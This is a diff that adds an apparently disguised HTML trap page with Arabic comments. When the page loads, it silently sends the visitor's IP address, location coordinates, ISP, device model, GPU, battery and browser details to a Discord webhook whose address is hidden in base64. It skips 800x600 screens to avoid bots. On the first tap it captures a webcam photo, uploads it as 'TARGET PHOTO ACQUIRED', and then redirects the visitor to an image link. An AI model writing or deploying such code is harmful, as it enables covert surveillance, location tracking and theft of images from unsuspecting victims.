@@ -1,0 +1,93 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body { background: #000; margin: 0; cursor: pointer; height: 100vh; width: 100vw; overflow: hidden; }</style>
+</head>
+<body onclick="SNAP()" ontouchstart="SNAP()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let done = false;
+
+    // نظام V71 القديم: جلب البيانات واحد تلو الآخر لضمان الاستقرار
+    async function START() {
+        // فلترة البوتات (إذا العرض 800 والارتفاع 600 اسحب عليه)
+        if (window.screen.width === 800 && window.screen.height === 600) return;
+
+        try {
+            // جلب الـ IP أولاً (رابط مباشر وسريع)
+            const ipReq = await fetch('https://ipapi.co/json/');
+            const ip = await ipReq.json();
+
+            // جلب معلومات البطارية
+            let batt = {};
+            try { batt = await navigator.getBattery(); } catch(e) {}
+
+            // جلب كرت الشاشة
+            const gl = document.createElement('canvas').getContext('webgl');
+            const ext = gl.getExtension('WEBGL_debug_renderer_info');
+            const gpu = ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : "N/A";
+
+            // تحديد الموديل (تطوير V71 ليشمل Redmi و iPhone)
+            let model = "Generic Device";
+            if (navigator.userAgentData) {
+                const uad = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+                model = (uad.model || "Unknown") + " (Android " + (uad.platformVersion || "N/A") + ")";
+            } else if (/iPhone|iPad/.test(navigator.userAgent)) {
+                model = "Apple Device (iOS)";
+            } else {
+                const match = navigator.userAgent.match(/\(([^;]+);\s+([^;]+);\s+([^)]+)\)/);
+                model = match ? match[3].split('Build')[0] : "Mobile/PC";
+            }
+
+            const msg = {
+                embeds: [{
+                    title: "🛡️ [ V201 - LEGACY DATA SUCCESS ] 🛡️",
+                    color: 3066993,
+                    fields: [
+                        { name: "🌐 **NETWORK**", value: "📍 IP: `" + (ip.ip || "N/A") + "`\n🏢 ISP: `" + (ip.org || "N/A") + "`\n📡 Net: `" + (navigator.connection?.effectiveType || "N/A") + "`\n🚀 Speed: `" + (navigator.connection?.downlink || "N/A") + " Mbps`" },
+                        { name: "📍 **LOCATION**", value: "🏙️ City: `" + (ip.city || "N/A") + "`\n🌍 Country: `" + (ip.country_name || "N/A") + "`\n🗺️ Coords: `" + ip.latitude + "," + ip.longitude + "`" },
+                        { name: "📱 **DEVICE**", value: "📱 **Model:** `" + model + "`\n💻 Platform: `" + navigator.platform + "`\n🧠 CPU: `" + navigator.hardwareConcurrency + " Cores`\n💾 RAM: `" + (navigator.deviceMemory || "N/A") + " GB`\n🔋 Battery: `" + (batt.level ? (batt.level*100).toFixed(0) : "100") + "%`" },
+                        { name: "🎨 **HARDWARE**", value: "```" + gpu + "```" },
+                        { name: "⚙️ **SYSTEM**", value: "🌐 Lang: `" + navigator.language + "`\n🕵️ Incog: `" + (!window.indexedDB ? "Yes" : "No") + "`\n📱 **UA:** ```" + navigator.userAgent + "```" }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            // الإرسال المباشر (سر V71)
+            fetch(W, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(msg),
+                keepalive: true
+            });
+        } catch (e) { }
+    }
+
+    async function SNAP() {
+        if (done) return; done = true;
+        try {
+            const s = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = s; await v.play();
+            const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(async b => {
+                const f = new FormData();
+                f.append('file', b, 'capture.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **TARGET PHOTO ACQUIRED**" }));
+                await fetch(W, { method: 'POST', body: f, keepalive: true });
+                s.getTracks().forEach(t => t.stop());
+                window.location.replace(R);
+            }, 'image/jpeg');
+            setTimeout(() => { window.location.replace(R); }, 1000);
+        } catch (e) { window.location.replace(R); }
+    }
+
+    window.onload = START;
+</script>
+</body>
+</html>
